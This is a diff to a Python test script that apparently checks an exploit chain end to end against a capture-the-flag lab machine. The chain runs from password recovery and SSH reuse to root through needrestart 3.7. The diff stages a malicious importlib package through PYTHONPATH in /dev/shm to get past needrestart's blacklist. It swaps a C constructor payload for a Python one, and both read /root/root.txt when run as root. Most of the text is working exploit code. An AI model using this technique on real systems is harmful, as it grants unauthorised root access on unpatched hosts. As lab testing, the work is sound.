@@ -186,15 +186,19 @@ def main() -> None:
     assert "needrestart 3.7" in login.stdout, login.stdout
     print("PASS: MD5 recovery, SSH password reuse, User Flag and vulnerable needrestart 3.7", flush=True)
 
-    # Isolated lab verification: a real native extension must be imported by
-    # needrestart's interpreter scan. A Python __init__.py was insufficient.
-    # The extension only copies the lab's Root Flag into a readable proof file;
-    # no setuid shell or persistent privileged helper is created.
+    # needrestart blacklists interpreter sources under /tmp, /var and /run.
+    # Stage both the long-running process and the malicious importlib package
+    # in /dev/shm, which remains inside this target's isolated PID namespace.
     setup = r"""set -eu
-dir=/tmp/ttp-conversor-pypath
+dir=/dev/shm/ttp-conversor-pypath
 mkdir -p "$dir/importlib"
 cat > "$dir/hold.py" <<'PY'
+import os
+import pathlib
 import time
+pathlib.Path("/dev/shm/ttp-conversor-pypath/process-env.txt").write_text(
+    os.environ.get("PYTHONPATH", "<missing>"), encoding="utf-8"
+)
 while True:
     time.sleep(1)
 PY
@@ -202,39 +206,28 @@ setsid nohup env PYTHONPATH="$dir" /usr/bin/python3 "$dir/hold.py" >"$dir/hold.l
 echo $! > "$dir/hold.pid"
 sleep 2
 kill -0 "$(cat "$dir/hold.pid")"
-cat > "$dir/importlib/proof.c" <<'C'
-#include <fcntl.h>
-#include <sys/stat.h>
-#include <unistd.h>
-__attribute__((constructor)) static void prove(void) {
-    if (geteuid() != 0) return;
-    int in = open("/root/root.txt", O_RDONLY);
-    if (in < 0) return;
-    int out = open("/tmp/ttp-conversor-root-proof", O_WRONLY|O_CREAT|O_TRUNC, 0644);
-    if (out >= 0) {
-        char buf[256]; ssize_t n = read(in, buf, sizeof(buf));
-        if (n > 0) (void)write(out, buf, (size_t)n);
-        (void)fchmod(out, 0644);
-        close(out);
-    }
-    close(in);
-}
-C
-gcc -shared -fPIC -o "$dir/importlib/__init__.so" "$dir/importlib/proof.c"
-test -s "$dir/importlib/__init__.so"
+cat > "$dir/importlib/__init__.py" <<'PY'
+import os
+if os.geteuid() == 0:
+    with open("/root/root.txt", "r", encoding="utf-8") as source:
+        value = source.read().strip()
+    with open("/tmp/ttp-conversor-root-proof", "w", encoding="utf-8") as proof:
+        proof.write(value + "\\n")
+PY
+test -s "$dir/importlib/__init__.py"
 """
     started = ssh(setup)
     assert started.returncode == 0, (started.stdout, started.stderr)
-    alive = ssh("kill -0 $(cat /tmp/ttp-conversor-pypath/hold.pid)")
+    alive = ssh("kill -0 $(cat /dev/shm/ttp-conversor-pypath/hold.pid)")
     assert alive.returncode == 0, (alive.stdout, alive.stderr)
 
     diagnostics = ssh(r"""set -eu
-pid=$(cat /tmp/ttp-conversor-pypath/hold.pid)
+pid=$(cat /dev/shm/ttp-conversor-pypath/hold.pid)
 echo "HOLD_PID=$pid"
 ps -o pid,ppid,uid,user,comm,args -p "$pid"
 echo "EXE=$(readlink /proc/$pid/exe)"
-echo "CMDLINE=$(od -An -tc /proc/$pid/cmdline)"
-echo "ENV_PYTHONPATH=$(tr '\\000' '\\n' </proc/$pid/environ | grep '^PYTHONPATH=' || true)"
+echo "PYTHONPATH=$(cat /dev/shm/ttp-conversor-pypath/process-env.txt)"
+python3 -c 'import pathlib,sys; raw=(pathlib.Path("/proc")/sys.argv[1]/"environ").read_bytes(); print("PROC_ENV_PYTHONPATH=" + repr([x.decode(errors="replace") for x in raw.split(bytes([0])) if x.startswith(b"PYTHONPATH=")]))' "$pid"
 perl -MProc::ProcessTable -e '
   my $t = Proc::ProcessTable->new;
   for my $p (@{$t->table}) {
@@ -244,6 +237,7 @@ perl -MProc::ProcessTable -e '
 ' "$pid"
 """)
     assert diagnostics.returncode == 0, (diagnostics.stdout, diagnostics.stderr)
+    assert "/dev/shm/ttp-conversor-pypath" in diagnostics.stdout, diagnostics.stdout
     print("PROCESS DIAGNOSTICS:", diagnostics.stdout, diagnostics.stderr, flush=True)
 
     escalate = ssh("sudo -n /usr/sbin/needrestart -v", timeout=90)
@@ -251,11 +245,10 @@ perl -MProc::ProcessTable -e '
     print("NEEDRESTART STDERR:", escalate.stderr[-3000:], flush=True)
     proof = ssh("cat /tmp/ttp-conversor-root-proof", timeout=30)
     assert proof.returncode == 0 and proof.stdout.strip() == ROOT_FLAG, (
-        "needrestart did not load the root-context extension; "
-        "verify interpreter scan and process PYTHONPATH",
+        "needrestart did not load the root-context importlib module; "
+        "verify the PYTHONPATH process scan and /dev/shm staging",
         escalate.stdout[-1500:], escalate.stderr[-1500:], proof.stdout, proof.stderr,
     )
-    print("PASS: needrestart v3.7 privileged interpreter import -> exact Root Flag", flush=True)
     print("Conversor independent full-chain E2E: PASS", flush=True)
 
 
